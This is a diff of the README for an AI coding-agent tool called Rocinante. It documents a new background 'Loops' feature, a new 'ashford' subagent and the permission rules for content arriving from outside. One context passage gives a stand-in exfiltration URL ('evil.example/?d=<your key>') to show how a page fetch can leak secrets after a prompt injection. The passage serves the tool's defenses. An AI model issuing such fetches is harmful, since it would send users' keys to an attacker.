@@ -161,7 +161,7 @@ adapts instead of stalling.
 | `/config` | agent summarizes your current config |
 | `/init` | explore the project and write `.rocinante/PILOT.md` |
 | `/commit` | agent-driven atomic git commit |
-| `/loop <interval> <prompt>` | recur a prompt (`30s`, `5m`, `1h`); `/loop` status; `/loop stop` |
+| `/loop <what you want>` | work in the background, again and again or whenever something arrives: `/loop 5m check the build`, `/loop listen on localhost port 8082`; `/loop` lists them, `/loop stop 2` ends one (see Loops) |
 | `/compact` | fold old turns into a summary now |
 | `/clear` | reset the conversation (keeps the system prompt); `/clear --all` also wipes BRAINBOX.md |
 | `/remember <rule>` | record a global preference/rule in `~/.rocinante/LESSONS.md` |
@@ -807,7 +807,7 @@ allow rules in every mode.
 
 ## Subagents (the crew)
 
-Rocinante ships a default crew of ten specialists (named after the
+Rocinante ships a default crew of eleven specialists (named after the
 Rocinante's crew in *The Expanse*), available via the `task` tool with zero
 config:
 
@@ -822,6 +822,7 @@ config:
 | `avasarala` | Data scientist — EDA, statistics, SQL/DuckDB, wrangling; runs Python/R |
 | `camina` | ML engineer — preprocessing, model selection/tuning, evaluation |
 | `monica` | Media producer — audio and image work with ferraus and pixelox (see Toolbox) |
+| `ashford` | Watchman — keeps your loops: starts, lists and stops them, and each loop has an ashford of its own (see Loops) |
 | `fred` | Decider — answers many questions at once, on his own model if you give him one (see Decisions) |
 
 `naomi` and `holden` search the web and read pages with two read-only
@@ -997,7 +998,8 @@ So while the main agent works, you can put a question to the captain:
 answers in the pane, searching the web when the answer needs it, and the
 main agent carries on undisturbed (what holden reads stays with him; see
 Outside content). A member starts only when a message reaches it, yours or
-a delegation from the main agent, never by itself.
+a delegation from the main agent, never by itself (a loop you started is
+the exception: its ashford works whenever the loop is due).
 The reply lands in the pane (`naomi → you`), and the transcript keeps one dim
 line each way so your scrollback stays complete. `@naomi status` (or `@naomi
 ?`) answers from the roster without calling a model; `@naomi !stop`
@@ -1037,6 +1039,95 @@ call; once it sees the main model stay loaded next to a subagent's model, that
 pair stops unloading for the session. If Ollama Cloud ever answers 429, the
 next startup suggests `/config set cloud_concurrency 10` for Max and Team
 plans.
+
+## Loops
+
+A loop does something again and again, or each time something arrives, while
+you carry on with the main agent. Say what you want after `/loop`, in your
+own words:
+
+```
+/loop 5m check git status and summarize new changes
+/loop i want you to check https://example.com every 5 mins
+/loop check the build every 30 seconds until it passes
+/loop listen on localhost port 8082 for any new message
+/loop listen to signal cli for new messages
+/loop listen to app.log and tell me about errors
+/loop listen to `kubectl get events -w` and explain warnings
+```
+
+Each loop gets a number (1, 2, 3, …) and an agent of its own, `ashford#1`,
+`ashford#2`, who works in the background. It never takes a turn of your
+conversation, and up to 20 loops run side by side. What a loop finds shows in
+the transcript as `ashford#1 → you: …`; a run that finds nothing new stays
+silent, and the same failure is told once.
+
+| To | Type |
+|---|---|
+| list the loops | `/loop`, `/loops`, or `@ashford show active loops` |
+| end one | `/loop stop 2`, `@ashford cancel loop 2`, or `@ashford#2 stop` |
+| end several, or all | `/loop stop 1 3`, `/loop stop all` |
+| tell a loop something | `@ashford#2 only tell me about errors` (its later runs know it too) |
+| see how one is doing | `@ashford#2` |
+| interrupt its current run | `@ashford#2 !stop` (the loop goes on) |
+| have the main agent told | `@ashford#2 report` |
+
+Listing and stopping take no model, so they work at once, even in the middle
+of a turn (in `--no-tui` mode, what you type waits for the turn to end). Numbers aren't used twice in a session.
+
+What Rocinante can read itself (an interval, a port, a file, a command in
+backticks, Signal) starts at once. Anything else goes to `ashford`, who
+works out what you mean, sets the loop up, or asks you what is missing. You can
+also just talk to him: `@ashford watch the downloads folder and tell me when
+a PDF lands`. The main agent can hand him a loop too.
+
+**Repeating.** The first run comes at once, then one every interval (at least
+5 seconds), counted from start to start. A run that takes longer than its
+interval delays the next one; missed runs aren't made up. Each run starts on
+an empty context, with the last report beside it, so it looks again instead
+of answering from memory. Without an interval ashford picks one. Say when a
+loop should end (`until it passes`) and it ends itself. Clock times (`every day
+at 9`) aren't supported: a loop lives only as long as the session, and
+isn't resumed with `-c`.
+
+**Listening.** The task runs when something arrives, not on a clock, and
+the loop remembers what came before. Messages that come close together are
+handled in one run.
+
+- **A port** (`listen on port 8082`): Rocinante opens it on this machine only
+  (127.0.0.1 and ::1). A web request (webhook) is one message and is answered
+  `200 ok` at once; otherwise each line is a message, and so is a bare
+  connection (a ping). If a program already runs on that port, the loop
+  connects to it instead and listens to what it sends (signal-cli's daemon,
+  for instance).
+- **A file** (`listen to app.log`): every new line.
+- **Signal**: with [signal-cli](https://github.com/AsamK/signal-cli)
+  installed and linked to your account. Only messages count, not typing or
+  read receipts; name the account (`+15551234567`) when signal-cli has
+  several. signal-cli takes the messages it receives off the server's queue
+  for this linked device; your phone and other devices keep theirs.
+- **A command** (in backticks): each line it prints. When it ends, it is
+  started again; one that only prints a list and ends (`ls`) counts the lines
+  that are new. A command that keeps failing ends the loop, with its error.
+
+A loop's commands end when the loop does, and with the session.
+
+**Permissions.** Loops follow the same rules as the crew: they ask in normal
+mode, and follow the main agent into auto and turbo. A question comes up
+tagged `[ashford#2]`, and only that loop waits for the answer; answer `a`
+(always) or add allow rules for what a loop does every time. What arrives at
+a listening loop was written by someone else, so even in auto mode it asks
+before each command (see Outside content).
+
+**Files.** A loop works in the project itself, not in a copy, so `git pull`
+or a commit in a loop stays. Its commands run beside the main agent's; its
+edits take turns with everyone else's.
+
+**Models.** Loops run on the main model and use its slots, so a frequent loop
+on a local model slows the conversation down. Give them another one with
+`[agents.ashford] model = "…"`. In `--no-tui` mode everything works the same,
+and reports print as `[crew] ashford#1 → you: …`. Loops work with
+`[crew] persistent = false` too.
 
 ## Decisions
 
@@ -1762,6 +1853,12 @@ main agent's auto mode start asking. The mark travels with what it hands on:
 its answer to a `task` and its `@name report` reach the main agent fenced as
 outside content, and mark the session then.
 
+**Loops** mark only themselves, although they can change things: a message
+that arrives at a listening loop doesn't make the main agent's auto mode
+start asking, but that loop then asks before every command. If it changes a
+file afterwards, the session is marked as well, since what it read may now
+be in the project.
+
 **Fetching a page.** A page fetch can carry data out in its address
 (`https://evil.example/?d=<your key>`). So once an agent has read outside
 content, a `web_fetch` of an address that wasn't in your messages, or listed
@@ -1822,8 +1919,10 @@ you can remove the install dir from your PATH (the uninstall prints where).
 - **LSP diagnostics say "pending"**: the language server is still
   indexing; ask the agent to use the `lsp` tool with `action=diagnostics`
   to re-check.
-- **Unattended `/loop`**: pair with `--mode auto` (hands-off — only deny
-  rules block), or the loop will sit waiting on a permission prompt.
+- **A loop waits for a permission**: `/loop` says `running now` and the
+  question is on screen. Answer `a` (always) while you're there, add an allow
+  rule, or use `--mode auto`; a loop that listens asks before commands in auto
+  mode too, unless an allow rule covers them.
 - **`/talk` sends your sentence before you finish**: raise `[voice]
   pause_ms` (e.g. `1200`). **It misses or mangles words**: speak closer to
   the mic, or switch to `stt_model = "small.en"`. **It is slow on an older
